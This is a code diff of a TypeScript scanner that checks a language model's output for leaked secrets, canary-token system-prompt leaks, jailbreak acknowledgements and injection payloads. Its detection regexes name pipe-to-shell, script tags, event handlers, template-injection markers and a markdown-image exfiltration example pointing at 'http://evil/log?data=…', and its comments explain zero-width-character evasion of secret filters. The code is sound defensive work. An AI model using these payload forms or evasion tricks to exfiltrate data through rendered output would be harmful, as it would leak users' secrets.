@@ -21,12 +21,10 @@ import { normalizeForInjectionScan } from "./heuristic.js";
 // LLM05). And a model can leak its own system prompt or a secret it was
 // shown, which is LLM02 / LLM07.
 //
-// Five checks. Inputs are Unicode-normalized first (homoglyph / zero-width /
-// fullwidth evasion defense). Secret + canary checks scan the FULL output
-// (a leak can sit anywhere); the structural checks scan a length-capped copy
-// (those payloads live in the first chunk):
+// Validate the full UTF-8 size before any check. All enabled checks inspect
+// the complete accepted output.
 //   1. secret_leak        — API keys, tokens, private keys, DSNs (full output)
-//   2. output_injection   — SQL / shell / HTML-JS / template / md-exfil (capped)
+//   2. output_injection   — SQL / shell / HTML-JS / template / md-exfil
 //   3. system_prompt_leak — canary-token leak (exact, full) + heuristic phrasing
 //   4. pii_detected       — reuses the input-side PIIScanner
 //   5. jailbreak_indicator— compliance-preamble / mode-switch acknowledgement
@@ -86,13 +84,12 @@ const INJECTION_PATTERNS: Array<{
   { id: "OUTI-SH-3", sink: "shell", re: /\|\s*(?:sh|bash|zsh|python[0-9.]*)\b/i, label: "pipe to interpreter" },
   // HTML / JS (XSS)
   { id: "OUTI-XSS-1", sink: "html", re: /<script[\s>]/i, label: "<script> tag" },
-  { id: "OUTI-XSS-2", sink: "html", re: /\bon(?:error|load|click|mouseover)\s*=\s*["']?[^"'>]{1,200}/i, label: "inline event handler" },
+  { id: "OUTI-XSS-2", sink: "html", re: /\bon[a-z][\w:-]*\s*=\s*["']?[^"'>]{1,200}/i, label: "inline event handler" },
   { id: "OUTI-XSS-3", sink: "html", re: /\bjavascript:\s*[^\s"']{1,200}/i, label: "javascript: URI" },
   { id: "OUTI-XSS-4", sink: "html", re: /<iframe[\s>]|<img[^>]{0,200}\bsrc\s*=\s*["']?\s*(?:javascript|data):/i, label: "iframe / data-URI image" },
   // Markdown-image data exfiltration: ![x](http://evil/log?data=…). When a
   // renderer auto-loads the image the query string leaks whatever the model
   // was told to embed. The most-overlooked LLM05 class (review: Research).
-  { id: "OUTI-MDEXF", sink: "html", re: /!\[[^\]]{0,200}\]\(\s*https?:\/\/[^)\s]{1,300}[?&][\w-]{1,40}=/i, label: "markdown-image data exfiltration" },
   // Template / SSTI
   { id: "OUTI-SSTI-1", sink: "template", re: /\{\{[^}]{0,200}(?:constructor|process|require|global|__proto__|self\.|cycler)[^}]{0,200}\}\}/i, label: "template-injection payload" },
   { id: "OUTI-SSTI-2", sink: "template", re: /<%[^%]{0,200}(?:system|exec|require|eval)[^%]{0,200}%>/i, label: "ERB/EJS injection" },
@@ -148,7 +145,9 @@ export interface OutputScanConfig {
     systemPromptLeak?: boolean;
     jailbreak?: boolean;
   };
-  /** Override the byte cap on the scanned region. Default 256 KB. */
+  /** Exact host names allowed for embedded remote resources. */
+  allowedResourceHosts?: readonly string[];
+  /** Block larger responses before normalization. Default 256 KiB. */
   maxBytes?: number;
 }
 
@@ -197,21 +196,14 @@ export class OutputScanner {
     const checks = this.config.checks ?? {};
     const maxBytes = this.config.maxBytes ?? DEFAULT_MAX_OUTPUT_BYTES;
 
-    const safeOutput = typeof output === "string" ? output : "";
-
-    // Capped copy for the *structural* checks (injection / leak-phrasing /
-    // jailbreak) — those payloads live in the first chunk and the regex over
-    // a 1 MB response would pressure GC. Normalized so homoglyph / zero-width
-    // / fullwidth evasion can't slip a payload past the patterns (review H6).
-    const cappedDetect = normalizeForInjectionScan(
-      safeOutput.length > maxBytes ? safeOutput.slice(0, maxBytes) : safeOutput,
-    );
-
-    // Secrets and canaries can sit ANYWHERE in the output, and the secret
-    // patterns are anchored + linear — so they scan the FULL output, not the
-    // cap (review C1: a key padded past 256 KB must not slip through). Also
-    // normalized for the same evasion defense.
-    const fullDetect = normalizeForInjectionScan(safeOutput);
+    if (!Number.isSafeInteger(maxBytes) || maxBytes < 0 || typeof output !== "string" ||
+        output.length > maxBytes || Buffer.byteLength(output, "utf8") > maxBytes) {
+      return { safe: false, decision: "block", sanitized: "",
+        violations: [{ type: "content_policy", scanner: "output", score: 1, threshold: 1,
+          message: "Output exceeds scan limit or has invalid size" }],
+        meta: { scanDurationMs: performance.now() - start, checksRun: ["output-size"] } };
+    }
+    const fullDetect = normalizeForInjectionScan(output);
 
     let sanitized = output;
     let worst: ScanDecision = "allow";
@@ -238,31 +230,11 @@ export class OutputScanner {
           });
           bump("block");
           matchedSecretREs.push(re);
-          // First pass: redact every occurrence in the raw output. This is the
-          // clean case and preserves the surrounding formatting.
-          sanitized = sanitized.replace(globalCopy(re), SECRET_REDACTION);
         }
       }
-      // Scrub-on-block guarantee: detection saw the secret in the NORMALIZED
-      // text, but the raw `.replace()` above can miss a key that was split by
-      // invisible chars ("sk-ant-...<ZWSP>...") — the raw form doesn't match
-      // the anchored pattern, so the live key would survive in `sanitized`.
-      // If any matched pattern still hits the normalized sanitized output, the
-      // evasion-split key got through: strip the zero-width chars (they are
-      // invisible, so this never alters how benign text reads) so the key
-      // collapses, then redact again. The result: `sanitized` is free of the
-      // live secret regardless of the evasion used.
       if (matchedSecretREs.length > 0) {
-        const stillLeaks = (): boolean =>
-          matchedSecretREs.some((re) =>
-            re.test(normalizeForInjectionScan(sanitized)),
-          );
-        if (stillLeaks()) {
-          sanitized = stripZeroWidth(sanitized);
-          for (const re of matchedSecretREs) {
-            sanitized = sanitized.replace(globalCopy(re), SECRET_REDACTION);
-          }
-        }
+        sanitized = fullDetect;
+        for (const re of matchedSecretREs) sanitized = sanitized.replace(globalCopy(re), SECRET_REDACTION);
       }
     }
 
@@ -270,9 +242,14 @@ export class OutputScanner {
     if (checks.injection !== false) {
       checksRun.push("injection");
       const allowedSinks = this.config.sinks;
+      if ((!allowedSinks || allowedSinks.includes("html")) && hasExternalResource(fullDetect, this.config.allowedResourceHosts)) {
+        violations.push({ type: "output_injection", scanner: "output", score: 0.85, threshold: 0.5,
+          message: "Remote resource outside allowed hosts", detail: "Rule OUTI-MDEXF (sink=html)" });
+        bump("block");
+      }
       for (const { id, sink, re, label } of INJECTION_PATTERNS) {
         if (allowedSinks && !allowedSinks.includes(sink)) continue;
-        if (re.test(cappedDetect)) {
+        if (re.test(fullDetect)) {
           violations.push({
             type: "output_injection",
             scanner: "output",
@@ -292,9 +269,9 @@ export class OutputScanner {
       const tokens = normalizeTokens(this.config.canaryTokens);
       let canaryHit = false;
       for (const token of tokens) {
-        // Check the FULL output, not the capped copy — a leak past 256 KB is
-        // still a leak, and an exact substring search is cheap.
-        if (token.length >= 4 && output.includes(token)) {
+        const normalized = normalizeForInjectionScan(token);
+        if (token.length >= 4 &&
+            (output.includes(token) || (normalized.length > 0 && fullDetect.includes(normalized)))) {
           canaryHit = true;
           violations.push({
             type: "system_prompt_leak",
@@ -311,7 +288,7 @@ export class OutputScanner {
       // double-reporting and keeps the low-confidence signal subordinate.
       if (!canaryHit && tokens.length === 0) {
         for (const re of SYSTEM_LEAK_PATTERNS) {
-          if (re.test(cappedDetect)) {
+          if (re.test(fullDetect)) {
             violations.push({
               type: "system_prompt_leak",
               scanner: "output",
@@ -331,7 +308,7 @@ export class OutputScanner {
     if (checks.jailbreak !== false) {
       checksRun.push("jailbreak");
       for (const re of JAILBREAK_PATTERNS) {
-        if (re.test(cappedDetect)) {
+        if (re.test(fullDetect)) {
           violations.push({
             type: "jailbreak_indicator",
             scanner: "output",
@@ -357,6 +334,10 @@ export class OutputScanner {
       bump(piiResult.decision);
     }
 
+    if (checks.secrets !== false && violations.some(v => v.type === "secret_leak")) {
+      const after = normalizeForInjectionScan(sanitized);
+      if (SECRET_PATTERNS.some(({ re }) => re.test(after))) sanitized = "";
+    }
     return {
       safe: worst === "allow",
       decision: worst,
@@ -409,10 +390,18 @@ function globalCopy(re: RegExp): RegExp {
   return new RegExp(re.source, re.flags.includes("g") ? re.flags : re.flags + "g");
 }
 
-// Zero-width / BOM chars (U+200B..U+200D, U+2060, U+FEFF) used to fragment a
-// secret across a pattern boundary. Stripping them is safe in `sanitized`
-// because they render as nothing — benign visible text is unaffected.
-const OUTPUT_ZERO_WIDTH_RE = /[\u200B-\u200D\u2060\uFEFF]/g;
-function stripZeroWidth(s: string): string {
-  return s.replace(OUTPUT_ZERO_WIDTH_RE, "");
+// Inspect destinations, including Markdown definitions and HTML/CSS references.
+// Plain prose containing a URL does not itself fetch a resource.
+function hasExternalResource(text: string, hosts: readonly string[] = []): boolean {
+  const destinations = /(?:\]\s*\(|\]\s*:|\b(?:src|srcset|href|poster|action|background|data|url)\s*=|\burl\s*\(|@import\s+)\s*(?:["'<]\s*)?((?:https?:)?\/\/[^\s"'<>)]*)/gi;
+  if (/<meta\b[^>]{0,2048}?\bhttp-equiv\s*=\s*["']?refresh\b/i.test(text)) return true;
+  const allowed = new Set(hosts.map(host => host.toLowerCase()));
+  for (const match of text.matchAll(destinations)) {
+    if (!allowed.size) return true;
+    try {
+      const destination = new URL(match[1]!, "https://example.invalid");
+      if (destination.username || destination.password || !allowed.has(destination.hostname)) return true;
+    } catch { return true; }
+  }
+  return false;
 }
